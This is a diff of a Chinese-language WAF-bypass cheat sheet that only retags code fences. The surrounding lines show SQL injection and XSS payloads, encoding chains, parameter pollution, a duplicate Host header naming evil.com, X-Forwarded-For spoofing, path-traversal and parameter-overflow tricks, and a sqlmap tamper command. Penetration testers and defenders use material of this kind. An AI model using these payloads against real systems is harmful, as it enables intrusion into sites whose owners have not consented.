@@ -11,7 +11,7 @@
 
 ## 1. 绕过层次总览
 
-```
+```text
 ┌──────────────────┐
 │ 应用层绕过       │ ← 大小写/编码/注释/等价替换/混淆
 ├──────────────────┤
@@ -29,7 +29,7 @@
 
 ### 2.1 URL 编码
 
-```
+```text
 # 单次编码
 '  → %27
 "  → %22
@@ -67,7 +67,7 @@ FROM_BASE64('YWRtaW4=')
 
 ### 2.3 编码叠加大法
 
-```
+```text
 # 原始 Payload: <script>alert(1)</script>
 # 步骤:
 1. Base64: PHNjcmlwdD5hbGVydCgxKTwvc2NyaXB0Pg==
@@ -128,7 +128,7 @@ LIMIT 1 = LIMIT 1 OFFSET 0
 
 ### 4.1 利用不同平台参数解析差异
 
-```
+```text
 # 同时传多个同名参数:
 ?id=1&id=2
 
@@ -141,7 +141,7 @@ Node.js     → id=['1','2']  (数组)
 
 ### 4.2 HPP 绕过 WAF 实例
 
-```
+```sql
 # 场景: WAF 检测 id 参数 → 看到 id=1 (干净) → 放行, 但后端拿到的是 id=2 (恶意)
 
 # SQLi HPP
@@ -207,7 +207,7 @@ Transfer-Encoding: chunked
 
 ### 6.1 HTTP/1.1 与 HTTP/1.0
 
-```
+```text
 # HTTP/1.0 无 Host 头 → 部分WAF根据Host匹配规则 → 可能绕过
 GET /vuln.php?id=1' HTTP/1.0
 
@@ -226,7 +226,7 @@ Host: target.com
 
 ### 6.2 HTTP 动词绕过
 
-```
+```text
 # 认证绕过
 GET /admin → 403
 POST /admin → 200 (WAF 只拦截 GET)
@@ -243,7 +243,7 @@ X-HTTP-Method-Override: POST
 
 ### 6.3 Host 头绕过
 
-```
+```text
 # 双 Host
 Host: target.com
 Host: evil.com           # WAF检查第一个 → 后端可能用第二个
@@ -263,7 +263,7 @@ Host: evil.com#target.com
 
 ### 7.1 JSON / XML 绕过
 
-```
+```text
 # WAF 可能只检查 form-urlencoded → 用 JSON 传参
 POST /api/login HTTP/1.1
 Content-Type: application/json
@@ -280,7 +280,7 @@ Content-Type: application/xml
 
 ### 7.2 multipart/form-data 绕过
 
-```
+```text
 # WAF 检查 boundary 内容不够彻底
 POST /upload HTTP/1.1
 Content-Type: multipart/form-data; boundary=----aaa
@@ -298,7 +298,7 @@ Content-Disposition: form-data; name="id"
 
 ### 8.1 IP 伪造头
 
-```
+```text
 # CDN/反向代理后 → 后端从这些头取真实IP
 X-Forwarded-For: 127.0.0.1
 X-Forwarded-For: 127.0.0.1, 127.0.0.2, 192.168.1.1
@@ -315,7 +315,7 @@ X-Forwarded-For: 10.0.0.1
 
 ### 8.2 路径遍历绕过
 
-```
+```text
 # WAF 规则: /admin/* → 拦截
 /admin/../admin/login         → 路径规范化后 = /admin/login
 /admin/./login
@@ -341,7 +341,7 @@ GET /?AAAAAA...(10000个A)...AAA=1'+OR+1=1-- HTTP/1.1
 
 ### 9.2 参数数量溢出
 
-```
+```text
 # 大量无害参数 + 1个恶意参数 → WAF 可能只检测前N个
 GET /?a=1&b=2&c=3&d=4&e=5&f=6&g=7&...(200个)...&id=1' OR 1=1--
 ```
@@ -375,7 +375,7 @@ sqlmap -u "URL" --tamper=space2comment,randomcase,between,charencode --batch
 
 ## 11. 实战绕过流程
 
-```
+```text
 Step 1: 发送正常请求 → 记录响应特征 (状态码/响应体长度/关键字符串)
 Step 2: 发送带基础 Payload 的请求 → 是否被拦截? (403/页面变了/空响应)
 Step 3: 判断拦截层:
